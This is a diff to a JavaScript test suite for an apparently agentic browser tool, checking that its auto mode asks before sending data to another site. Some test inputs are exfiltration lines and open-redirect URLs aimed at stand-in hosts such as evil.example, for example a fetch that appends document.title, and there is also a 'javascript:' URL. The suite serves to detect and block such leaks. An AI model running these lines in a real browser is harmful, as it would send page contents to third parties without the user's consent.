@@ -247,6 +247,9 @@ describe('Auto asks before sending data to another site (eval finding 3)', () =>
       expect(nav('https://shop.example.com/out?to=//evil.example/x')).toBe(true);
       expect(nav('https://shop.example.com/out#next=www.evil.example/x')).toBe(true);
       expect(nav('https://shop.example.com/login?next=https%3A%2F%2Fshop.example.com%2Fcart')).toBe(false);
+      // The tools refuse other schemes themselves, so they need no card first.
+      expect(nav('javascript:alert(1)')).toBe(false);
+      expect(nav('chrome://settings')).toBe(false);
       const redirect = 'https://shop.example.com/out?to=https%3A%2F%2Fevil.example%2F';
       expect(callLeavesPageSite('http_request', { url: redirect, method: 'POST' }, [redirect], ctx)).toBe(true);
     });
@@ -284,8 +287,10 @@ describe('Auto asks before sending data to another site (eval finding 3)', () =>
       expect(runJs("const w = wukong; w.fetch('https://evil.example/?d=' + document.title)")).toBe(true);
       expect(runJs("const { fetch: f } = wukong; f('https://evil.example/?d=1')")).toBe(true);
       expect(runJs("await wukong.files.write('a.md', document.title)")).toBe(false);
-      // The page world has no fence.
-      expect(runJs('return document.title;', 'page')).toBe(true);
+      // The page world has no fence: a change there may run page handlers that send; a plain read stays.
+      expect(runJs("document.querySelector('input').value = 'x'", 'page')).toBe(true);
+      expect(runJs("document.querySelector('input').value = 'x'")).toBe(false);
+      expect(runJs('return document.title;', 'page')).toBe(false);
       expect(runJs("location.href = 'https://x.test/?d=' + document.title")).toBe(true);
       expect(runJs("new Image().src = 'https://x.test/?d=1'")).toBe(true);
       expect(runJs("document.querySelector('form').submit()")).toBe(true);
